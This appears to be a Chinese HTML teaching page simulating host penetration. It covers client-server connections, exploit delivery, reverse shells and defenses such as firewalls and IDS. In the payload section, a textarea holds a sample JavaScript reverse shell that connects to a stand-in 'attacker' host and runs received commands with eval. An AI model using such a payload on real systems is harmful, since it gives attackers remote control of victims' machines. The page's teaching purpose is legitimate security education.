@@ -1,0 +1,212 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>主机渗透原理演示 - 网络安全教学</title>
+<link rel="stylesheet" href="../../_shared/courseware-kit.css">
+<link rel="stylesheet" href="assets/msf.css">
+<script src="../../_shared/theme-boot.js"></script>
+</head>
+<body class="cw">
+
+<div class="cw-page">
+
+  <header class="cw-head">
+    <ol class="cw-crumbs">
+      <li class="cw-crumbs__item">网络安全</li>
+      <li class="cw-crumbs__item cw-crumbs__item--current">共 4 章</li>
+    </ol>
+    <h1 class="cw-title"><i class="cw-icon" data-lucide="Lock"></i>主机渗透原理演示</h1>
+    <p class="cw-lead">了解网络通信与渗透攻击的基本原理</p>
+    <span class="cw-badge cw-badge--warn">教学仿真</span>
+  </header>
+
+  <main class="cw-body msf">
+
+    <div class="cw-callout cw-callout--warn">
+      <span class="cw-callout__title"><i class="cw-icon" data-lucide="TriangleAlert"></i>教育声明：</span>
+      本演示仅用于教育目的，帮助理解网络安全原理。请勿将所学知识用于非法用途。
+    </div>
+
+    <!-- 第一部分：网络程序通信原理 -->
+    <section class="cw-chapter demo-section" id="comm" data-title="第一部分：网络程序通信原理" data-desc="客户端-服务器通信模式与 TCP 握手">
+      <span class="cw-chapter__index">第 1 章 / 共 4 章</span>
+      <h3 class="section-title"><i class="cw-icon" data-lucide="Radio"></i>第一部分：网络程序通信原理</h3>
+
+      <div class="cw-callout cw-callout--info explanation">
+        <span class="cw-callout__title">客户端-服务器通信模式</span>
+        <p>在网络编程中，最常见的通信模式是客户端-服务器模式。客户端主动发起连接请求，服务器监听并响应这些请求。</p>
+      </div>
+
+      <div class="network-diagram" id="normalComm">
+        <div class="device client">
+          <div class="device-icon"><i class="cw-icon" data-lucide="Laptop"></i></div>
+          <div class="device-label">客户端</div>
+          <div class="device-note">发起连接</div>
+        </div>
+        <div class="connection" id="normalConnection"></div>
+        <div class="device server">
+          <div class="device-icon"><i class="cw-icon" data-lucide="Server"></i></div>
+          <div class="device-label">服务器</div>
+          <div class="device-note">监听响应</div>
+        </div>
+      </div>
+
+      <div class="control-panel">
+        <div class="controls">
+          <button type="button" class="cw-btn cw-btn--primary" onclick="simulateNormalConnection()"><i class="cw-icon" data-lucide="Link"></i>建立正常连接</button>
+          <button type="button" class="cw-btn" onclick="sendNormalData()"><i class="cw-icon" data-lucide="ArrowUp"></i>发送数据</button>
+          <button type="button" class="cw-btn" onclick="closeNormalConnection()"><i class="cw-icon" data-lucide="CircleX"></i>断开连接</button>
+        </div>
+        <div class="cw-term msf-log">
+          <div class="cw-term__body" id="normalLog"></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 第二部分：漏洞利用与Payload -->
+    <section class="cw-chapter demo-section" id="exploit" data-title="第二部分：漏洞利用与Payload传输" data-desc="扫描、构造载荷与投递">
+      <span class="cw-chapter__index">第 2 章 / 共 4 章</span>
+      <h3 class="section-title"><i class="cw-icon" data-lucide="Target"></i>第二部分：漏洞利用与Payload传输</h3>
+
+      <div class="cw-callout cw-callout--info explanation">
+        <span class="cw-callout__title">什么是漏洞利用？</span>
+        <p>漏洞利用是指攻击者利用目标系统中的安全漏洞，向目标发送特制的恶意代码（Payload），使其在目标机器上执行。</p>
+      </div>
+
+      <div class="step-indicator">
+        <div class="step" id="step1">1</div>
+        <div class="step" id="step2">2</div>
+        <div class="step" id="step3">3</div>
+        <div class="step" id="step4">4</div>
+      </div>
+
+      <div class="vulnerability-demo">
+        <div class="vuln-col">
+          <h4 class="vuln-title"><i class="cw-icon" data-lucide="Search"></i>漏洞扫描</h4>
+          <button type="button" class="cw-btn cw-btn--primary" onclick="scanVulnerabilities()">扫描目标漏洞</button>
+          <div id="vulnResults"></div>
+        </div>
+        <div class="vuln-col">
+          <h4 class="vuln-title"><i class="cw-icon" data-lucide="Package"></i>Payload构造</h4>
+          <button type="button" class="cw-btn" onclick="deployPayload()"><i class="cw-icon" data-lucide="Zap"></i>部署PAYLOAD</button>
+          <textarea class="cw-field__area msf__area" id="payloadInput" placeholder="输入恶意代码...">
+// 反向Shell Payload示例
+socket = new WebSocket('ws://attacker:4444');
+socket.onopen = function() {
+    // 建立与攻击者的连接
+    console.log('Connected to attacker');
+    // 发送系统信息
+    socket.send('System compromised!');
+};
+socket.onmessage = function(event) {
+    // 执行来自攻击者的命令
+    eval(event.data);
+};
+          </textarea>
+        </div>
+      </div>
+
+      <div class="network-diagram" id="exploitComm">
+        <div class="device hacker">
+          <div class="device-icon"><i class="cw-icon" data-lucide="Skull"></i></div>
+          <div class="device-label">攻击者</div>
+          <div class="device-note" id="hackerStatus">准备攻击</div>
+        </div>
+        <div class="connection malicious" id="exploitConnection">
+          <div class="payload-packet" id="payloadPacket"></div>
+        </div>
+        <div class="device target">
+          <div class="device-icon"><i class="cw-icon" data-lucide="Target"></i></div>
+          <div class="device-label">目标机器</div>
+          <div class="device-note" id="targetStatus">等待连接</div>
+        </div>
+      </div>
+
+      <div class="control-panel">
+        <div class="cw-term msf-log">
+          <div class="cw-term__body" id="exploitLog"></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 第三部分：反向Shell连接 -->
+    <section class="cw-chapter demo-section" id="shell" data-title="第三部分：反向Shell连接原理" data-desc="被控端主动回连，绕过防火墙">
+      <span class="cw-chapter__index">第 3 章 / 共 4 章</span>
+      <h3 class="section-title"><i class="cw-icon" data-lucide="RefreshCw"></i>第三部分：反向Shell连接原理</h3>
+
+      <div class="cw-callout cw-callout--info explanation">
+        <span class="cw-callout__title">反向Shell的工作原理</span>
+        <p>与正常的客户端-服务器模式相反，在反向Shell中，被入侵的目标机器（通常在防火墙后）主动连接到攻击者的机器，从而绕过防火墙限制。</p>
+      </div>
+
+      <div class="network-diagram" id="reverseShell">
+        <div class="device hacker">
+          <div class="device-icon"><i class="cw-icon" data-lucide="Skull"></i></div>
+          <div class="device-label">攻击者监听器</div>
+          <div class="device-note"><span class="status-indicator disconnected" id="listenerStatus"></span>等待连接</div>
+        </div>
+        <div class="connection malicious reverse" id="reverseConnection">
+          <div class="reverse-packet" id="reversePacket"></div>
+        </div>
+        <div class="device target">
+          <div class="device-icon"><i class="cw-icon" data-lucide="Target"></i></div>
+          <div class="device-label">被控目标</div>
+          <div class="device-note"><span class="status-indicator disconnected" id="shellStatus"></span>Payload运行中</div>
+        </div>
+      </div>
+
+      <div class="control-panel">
+        <div class="controls">
+          <button type="button" class="cw-btn cw-btn--primary" onclick="startListener()"><i class="cw-icon" data-lucide="Radio"></i>启动监听器</button>
+          <button type="button" class="cw-btn" onclick="triggerReverseShell()"><i class="cw-icon" data-lucide="Flame"></i>触发反向Shell</button>
+          <button type="button" class="cw-btn" onclick="executeCommand()" id="cmdBtn" disabled><i class="cw-icon" data-lucide="Zap"></i>执行命令</button>
+          <button type="button" class="cw-btn" onclick="terminateSession()"><i class="cw-icon" data-lucide="CircleX"></i>终止会话</button>
+        </div>
+
+        <div class="msf__cmd">
+          <input type="text" class="cw-field__input" id="commandInput" placeholder="输入要执行的命令..." disabled>
+        </div>
+
+        <div class="cw-term msf-log">
+          <div class="cw-term__body" id="shellLog"></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 第四部分：防护措施 -->
+    <section class="cw-chapter demo-section" id="defense" data-title="第四部分：防护措施与检测" data-desc="补丁、防火墙、IDS/EDR 与审计">
+      <span class="cw-chapter__index">第 4 章 / 共 4 章</span>
+      <h3 class="section-title"><i class="cw-icon" data-lucide="Shield"></i>第四部分：防护措施与检测</h3>
+
+      <div class="cw-callout cw-callout--info explanation">
+        <span class="cw-callout__title">如何防护此类攻击？</span>
+        <ul class="cw-list-disc msf__list">
+          <li>及时更新系统和软件补丁</li>
+          <li>使用防火墙阻止可疑的出站连接</li>
+          <li>部署入侵检测系统(IDS)监控异常网络流量</li>
+          <li>实施端点检测与响应(EDR)解决方案</li>
+          <li>定期进行安全审计和渗透测试</li>
+        </ul>
+      </div>
+
+      <div class="control-panel">
+        <div class="controls">
+          <button type="button" class="cw-btn cw-btn--primary" onclick="enableFirewall()"><i class="cw-icon" data-lucide="Flame"></i>启用防火墙</button>
+          <button type="button" class="cw-btn" onclick="runIDS()"><i class="cw-icon" data-lucide="Search"></i>运行入侵检测</button>
+          <button type="button" class="cw-btn" onclick="updateSecurity()"><i class="cw-icon" data-lucide="RefreshCw"></i>更新安全补丁</button>
+        </div>
+        <div class="cw-term msf-log">
+          <div class="cw-term__body" id="securityLog"></div>
+        </div>
+      </div>
+    </section>
+
+  </main>
+</div>
+
+<script src="../../_shared/courseware-kit.js"></script>
+<script src="assets/msf.js"></script>
+</body>
+</html>
